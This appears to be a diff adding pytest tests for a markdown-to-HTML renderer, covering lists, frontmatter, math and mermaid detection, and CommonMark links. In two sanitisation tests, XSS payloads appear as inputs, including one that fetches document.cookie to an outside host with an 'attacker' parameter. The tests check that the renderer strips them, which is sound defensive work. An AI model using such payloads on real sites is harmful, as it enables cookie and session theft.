+    code = BeautifulSoup(html, "html.parser").find(
+        'div', {'class': 'highlight'}
+    )
+    assert code
+    assert (
+        """ int main(int argc, char **argv) {
+  }\n"""
+        == code.text
+    )
+
+
+def test_indent_preformatted_issue212():
+    md = """# Example page
+
+    This is preformatted.
+
+This is regular."""
+    html, _, _ = render.markdown(md)
+    pre = BeautifulSoup(html, "html.parser").find('pre')
+    assert pre
+    assert """This is preformatted.\n""" == pre.text
+
+
+def test_nested_list():
+    md = """# Nested lists
+1. A
+    - B
+    - C
+2. D
+"""
+    html, _, _ = render.markdown(md)
+    ol = BeautifulSoup(html, "html.parser").find('ol')
+    assert ol
+    li = ol.find_all("li")  # pyright: ignore
+    assert len(li) == 4
+    ul = li[0].find("ul")
+    assert ul
+    li = ul.find_all("li")  # pyright: ignore
+    assert len(li) == 2
+
+
+def test_empty_blocks_issue216():
+    md = """:::info
+:::
+    """
+    html, _, _ = render.markdown(md)
+    assert html
+
+    md = """>|"""
+    html, _, _ = render.markdown(md)
+    assert html
+
+
+def test_frontmatter():
+    md = """---
+title: Title from frontmatter
+tag: test
+date: 2025-04-06 11:05:01
+---
+    """
+    html, _, _ = render.markdown(md)
+    soup = BeautifulSoup(html, "html.parser")
+    assert soup
+    # check if the "title" key added a <h1></h1>
+    h1 = soup.find("h1")
+    assert h1
+    assert h1.text == "Title from frontmatter"
+    # check if the tag was added to the frontmatter
+    details = soup.find("details", {"id": "frontmatter"})
+    assert details
+    pre = details.find("pre")
+    assert pre is not None
+    assert hasattr(pre, "text")
+    assert "tag: test" in pre.text  # pyright:ignore
+
+
+def test_library_requirements_mermaid():
+    md = """
+```mermaid
+graph TD;
+    A-->B;
+```
+"""
+    html, toc, library_requirements = render.markdown(md)
+    assert library_requirements['requires_mermaid'] is True
+    assert library_requirements['requires_mathjax'] is False
+    assert '<pre class="mermaid">' in html
+
+
+def test_library_requirements_mathjax_inline():
+    md = "This is inline math: `$a^2+b^2=c^2$`"
+    html, toc, library_requirements = render.markdown(md)
+    assert library_requirements['requires_mermaid'] is False
+    assert library_requirements['requires_mathjax'] is True
+    assert "\\(a^2+b^2=c^2\\)" in html
+
+
+def test_library_requirements_mathjax_inline_dollar():
+    md = "Some text $a=b$ more text."
+    html, toc, library_requirements = render.markdown(md)
+    assert library_requirements['requires_mathjax'] is True
+    assert "\\(a=b\\)" in html
+
+
+def test_library_requirements_mathjax_display_inline():
+    md = "Inline display: $$x+y=z$$ end."
+    html, toc, library_requirements = render.markdown(md)
+    assert library_requirements['requires_mathjax'] is True
+    assert "\\[x+y=z\\]" in html
+
+
+def test_library_requirements_mathjax_display_block():
+    md = """Some intro text.
+
+$$
+a^2 + b^2 = c^2
+$$
+
+End text."""
+    html, toc, library_requirements = render.markdown(md)
+    assert library_requirements['requires_mathjax'] is True
+    assert "\\[" in html and "\\]" in html
+
+
+def test_library_requirements_mathjax_block():
+    md = """# Math Example
+
+Here is a math block:
+
+```math
+x + y = z
+```
+
+End of example."""
+    html, toc, library_requirements = render.markdown(md)
+    assert library_requirements['requires_mermaid'] is False
+    assert library_requirements['requires_mathjax'] is True
+    assert "\\[x + y = z\\]" in html
+    assert "<h1" in html
+
+
+def test_library_requirements_both():
+    md = """
+# Test Page
+
+Inline math: `$E=mc^2$`
+
+```mermaid
+graph TD;
+    A-->B;
+```
+
+Math block:
+```math
+F = ma
+```
+"""
+    html, toc, library_requirements = render.markdown(md)
+    assert library_requirements['requires_mermaid'] is True
+    assert library_requirements['requires_mathjax'] is True
+    assert "\\(E=mc^2\\)" in html
+    assert '<pre class="mermaid">' in html
+    assert "\\[F = ma\\]" in html
+
+
+def test_library_requirements_none():
+    md = """
+# Simple Page
+
+Just some **bold** and *italic* text.
+
+- List item 1
+- List item 2
+
+| Column 1 | Column 2 |
+|----------|----------|
+| Cell 1   | Cell 2   |
+"""
+    html, toc, library_requirements = render.markdown(md)
+    assert library_requirements['requires_mermaid'] is False
+    assert library_requirements['requires_mathjax'] is False
+    assert "<strong>bold</strong>" in html
+    assert "<em>italic</em>" in html
+
+
+def test_img_escape():
+    text = "![\"onerror=\"alert(document.cookie)](http://example.com/notexisting.png)"
+    html, _, _ = render.markdown(text)
+    img_html = BeautifulSoup(html, "html.parser").find('img')
+    assert img_html
+    assert "onerror" not in img_html.attrs
+
+    md = "![\"onerror=\"fetch('https://example.com/?attacker='+document.cookie)](http://example.com/x.png)"
+    html, _, _ = render.markdown(md)
+    img_html = BeautifulSoup(html, "html.parser").find('img')
+    assert img_html
+    assert img_html.attrs.get("onerror", None) == None
+
+    text = "![](javascript:alert(document.cookie))"
+    html, _, _ = render.markdown(text)
+    img_html = BeautifulSoup(html, "html.parser").find('img')
+    assert img_html
+    assert img_html.attrs.get("src", None) == "#harmful-link"
+
+
+def test_link():
+    md = "[Some Text](http://example.com)"
+    html, _, _ = render.markdown(md)
+    a_html = BeautifulSoup(html, "html.parser").find('a')
+    assert a_html
+    assert a_html.attrs.get("href", None) == "http://example.com"
+    assert a_html.text == "Some Text"
+
+    md = "[](http://example.com)"
+    html, _, _ = render.markdown(md)
+    a_html = BeautifulSoup(html, "html.parser").find('a')
+    assert a_html
+    assert a_html.attrs.get("href", None) == "http://example.com"
+    assert a_html.text == "http://example.com"
+
+    md = "[Some Text](http://example.com \"With a title\")"
+    html, _, _ = render.markdown(md)
+    a_html = BeautifulSoup(html, "html.parser").find('a')
+    assert a_html
+    assert a_html.attrs.get("href", None) == "http://example.com"
+    assert a_html.attrs.get("title", None) == "With a title"
+
+    md = "[](http://example.com \"With a title\")"
+    html, _, _ = render.markdown(md)
+    a_html = BeautifulSoup(html, "html.parser").find('a')
+    assert a_html
+    assert a_html.attrs.get("href", None) == "http://example.com"
+    assert a_html.text == "http://example.com"
+    assert a_html.attrs.get("title", None) == "With a title"
+
+
+def test_link_ref_definition_double_quoted_title():
+    """CommonMark 4.7: [label]: URL "title" — definition is silent, ref renders as link."""
+    md = '[example]: http://example.com "Example title"\n\n[example]\n'
+    html, _, _ = render.markdown(md)
+    a_html = BeautifulSoup(html, "html.parser").find('a')
+    assert a_html
+    assert a_html.attrs.get("href") == "http://example.com"
+    assert a_html.attrs.get("title") == "Example title"
+    assert a_html.text == "example"
+
+
+def test_link_ref_definition_single_quoted_title():
+    """CommonMark 4.7: [label]: URL 'title' — definition is silent, ref renders as link."""
+    md = "[example]: http://example.com 'Example title'\n\n[example]\n"
+    html, _, _ = render.markdown(md)
+    a_html = BeautifulSoup(html, "html.parser").find('a')
+    assert a_html
+    assert a_html.attrs.get("href") == "http://example.com"
+    assert a_html.attrs.get("title") == "Example title"
+    assert a_html.text == "example"
+
+
+def test_link_ref_definition_paren_title():
+    """CommonMark 4.7: [label]: URL (title) — definition is silent, ref renders as link."""
+    md = "[example]: http://example.com (Example title)\n\n[example]\n"
+    html, _, _ = render.markdown(md)
+    a_html = BeautifulSoup(html, "html.parser").find('a')
+    assert a_html
+    assert a_html.attrs.get("href") == "http://example.com"
+    assert a_html.attrs.get("title") == "Example title"
+    assert a_html.text == "example"
+
+
+def test_link_ref_definition_no_title():
+    """CommonMark 4.7: [label]: URL — definition without title is silent, ref renders as link."""
+    md = "[example]: http://example.com\n\n[example]\n"
+    html, _, _ = render.markdown(md)
+    a_html = BeautifulSoup(html, "html.parser").find('a')
+    assert a_html
+    assert a_html.attrs.get("href") == "http://example.com"
+    assert a_html.attrs.get("title") is None
+    assert a_html.text == "example"
+
+
+def test_link_ref_definition_produces_no_output():
+    """CommonMark 4.7: a bare link reference definition must produce no output."""
+    for defn in [
+        "[x]: http://example.com\n",
+        '[x]: http://example.com "double"\n',
+        "[x]: http://example.com 'single'\n",
+        "[x]: http://example.com (paren)\n",
+    ]:
+        html, _, _ = render.markdown(defn)
+        assert (
+            BeautifulSoup(html, "html.parser").get_text().strip() == ""
+        ), f"definition produced output: {html!r}"
+
+
+def test_modeline_not_rendered():
+    """Link reference definitions with paren-delimited titles (e.g. vim modelines)
+    must be consumed silently and not appear in the rendered output."""
+    md = "[modeline]: # ( vim: set fenc=utf-8 spell tw=78 ft=markdown spl=en: )\n"
+    html, _, _ = render.markdown(md)
+    assert "modeline" not in html
+    assert "vim:" not in html
+
+
+def test_link_escape():
+    md = "[click me](javascript:alert(document.cookie))"
+    html, _, _ = render.markdown(md)
+    a_html = BeautifulSoup(html, "html.parser").find('a')
+    assert a_html
+    assert a_html.attrs.get("href", None) == "#harmful-link"
+
+    md = "[`fixed width code`](http://example.com)"
+    html, _, _ = render.markdown(md)
+    a_html = BeautifulSoup(html, "html.parser").find('a')
+    assert a_html
+    assert a_html.attrs.get("href", None) == "http://example.com"
+    assert a_html.text == "fixed width code"
+    code_html = a_html.findChild("code")
+    assert str(code_html) == "<code>fixed width code</code>"
